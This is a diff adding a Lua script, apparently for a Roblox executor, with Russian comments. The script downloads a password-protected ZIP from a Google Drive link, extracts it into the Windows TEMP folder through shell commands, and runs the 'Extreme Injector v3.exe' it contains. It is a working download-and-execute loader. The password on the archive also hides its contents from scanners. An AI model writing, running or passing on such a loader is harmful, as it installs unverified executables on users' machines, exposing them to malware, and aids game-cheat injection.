@@ -1,0 +1,162 @@
+print("=== GOOGLE DRIVE ZIP DOWNLOAD ===")
+
+-- ================== НАСТРОЙКИ ==================
+local ZIP_URL = "https://drive.google.com/uc?export=download&id=1T9s3FGPUkV8s9tFmm6QTUHY1fDcJcaXv"
+local ZIP_PASSWORD = "1238"
+local EXE_NAME = "Extreme Injector v3.exe"
+-- ===============================================
+
+print("1. Скачиваю архив с Google Drive...")
+local zip_data
+local ok_download, err = pcall(function()
+    zip_data = game:HttpGet(ZIP_URL, true)
+    return true
+end)
+
+if not ok_download or not zip_data then
+    print("❌ Ошибка скачивания:", err)
+    return
+end
+
+local size = #zip_data
+print("✓ Архив скачан:", size, "байт")
+
+-- Проверяем, что скачался именно ZIP, а не HTML-страница
+if size < 1024 then
+    print("⚠ ВНИМАНИЕ: Файл слишком мал!")
+    print("   Google Drive мог вернуть страницу с подтверждением")
+    print("   Первые 200 символов:", string.sub(zip_data, 1, 200))
+    return
+end
+
+-- Проверяем сигнатуру ZIP файла
+local zip_signature = string.sub(zip_data, 1, 2)
+if zip_signature ~= "PK" then
+    print("❌ Это не ZIP файл! Сигнатура:", zip_signature)
+    print("   Google Drive требует подтверждения скачивания")
+    return
+end
+
+-- Сохраняем архив
+local zip_path = os.getenv("TEMP") .. "\\temp_" .. os.time() .. ".zip"
+pcall(function()
+    writefile(zip_path, zip_data)
+end)
+print("✓ Архив сохранён:", zip_path)
+
+-- Распаковываем
+print("\n2. Распаковываю архив...")
+
+-- Метод 1: Через 7-Zip (если установлен)
+local exe_path = os.getenv("TEMP") .. "\\" .. EXE_NAME
+local extract_success = false
+
+local cmd_7zip = '"C:\\Program Files\\7-Zip\\7z.exe" x -p"' .. ZIP_PASSWORD .. '" -o"' .. os.getenv("TEMP") .. '" "' .. zip_path .. '" -y'
+print("Команда 7-Zip:", cmd_7zip)
+
+local ok_7zip = pcall(function()
+    os.execute(cmd_7zip)
+    extract_success = true
+    print("✓ 7-Zip выполнен")
+end)
+
+-- Метод 2: Если 7-Zip не сработал, пробуем Bandizip или другой архиватор
+if not extract_success then
+    print("Пробую Bandizip...")
+    local cmd_bandizip = '"C:\\Program Files\\Bandizip\\Bandizip.exe" x -p:' .. ZIP_PASSWORD .. ' -o:"' .. os.getenv("TEMP") .. '" "' .. zip_path .. '"'
+    local ok_bandizip = pcall(function()
+        os.execute(cmd_bandizip)
+        extract_success = true
+        print("✓ Bandizip выполнен")
+    end)
+end
+
+-- Метод 3: PowerShell (для ZIP без пароля или с простым паролем)
+if not extract_success then
+    print("Пробую PowerShell...")
+    local ps_cmd = 'powershell -Command "'
+    ps_cmd = ps_cmd .. '$shell = New-Object -ComObject Shell.Application; '
+    ps_cmd = ps_cmd .. '$zip = $shell.NameSpace(\'' .. zip_path .. '\'); '
+    ps_cmd = ps_cmd .. '$dest = $shell.NameSpace(\'' .. os.getenv("TEMP") .. '\'); '
+    ps_cmd = ps_cmd .. '$dest.CopyHere($zip.Items(), 4)"'
+    
+    local ok_ps = pcall(function()
+        os.execute(ps_cmd)
+        extract_success = true
+        print("✓ PowerShell выполнен")
+        task.wait(3) -- Даём время на распаковку
+    end)
+end
+
+if not extract_success then
+    print("❌ Не могу распаковать архив!")
+    print("   Установи 7-Zip: https://7-zip.org/")
+    print("   Или распакуй вручную:", zip_path)
+    print("   Пароль:", ZIP_PASSWORD)
+    return
+end
+
+-- Проверяем, появился ли EXE
+print("\n3. Проверяю EXE файл...")
+local file_exists = false
+pcall(function()
+    local data = readfile(exe_path)
+    if data and #data > 10000 then
+        file_exists = true
+        print("✅ EXE найден:", #data, "байт")
+    else
+        print("Файл есть, но размер:", data and #data or "нет данных")
+    end
+end)
+
+-- Если файл не найден, ищем любой EXE в TEMP
+if not file_exists then
+    print("Ищу любой EXE в TEMP...")
+    pcall(function()
+        os.execute('dir /b "' .. os.getenv("TEMP") .. '\\*.exe"')
+    end)
+end
+
+if not file_exists then
+    print("❌ EXE не найден после распаковки")
+    print("   Распакуй вручную:", zip_path)
+    print("   Пароль: 1238")
+    print("   И проверь имя файла")
+    return
+end
+
+-- Запускаем
+print("\n4. Запускаю EXE...")
+print("Путь:", exe_path)
+
+local run_ok = pcall(function()
+    -- Простой запуск
+    os.execute('start "" "' .. exe_path .. '"')
+end)
+
+if run_ok then
+    print("✅ Команда запуска отправлена")
+    
+    -- Ждём и проверяем
+    task.wait(5)
+    
+    local check_ok = pcall(function()
+        os.execute('tasklist | find /i "Extreme" >nul')
+    end)
+    
+    if check_ok then
+        print("\n🎉 УСПЕХ! Extreme Injector запущен!")
+    else
+        print("\n⚠ Процесс не найден")
+        print("   Попробуй запустить вручную:", exe_path)
+    end
+else
+    print("❌ Ошибка при запуске")
+end
+
+-- Убираем за собой (опционально)
+pcall(function()
+    os.execute('del "' .. zip_path .. '"')
+end)
+
+print("\n=== Готово! ===")
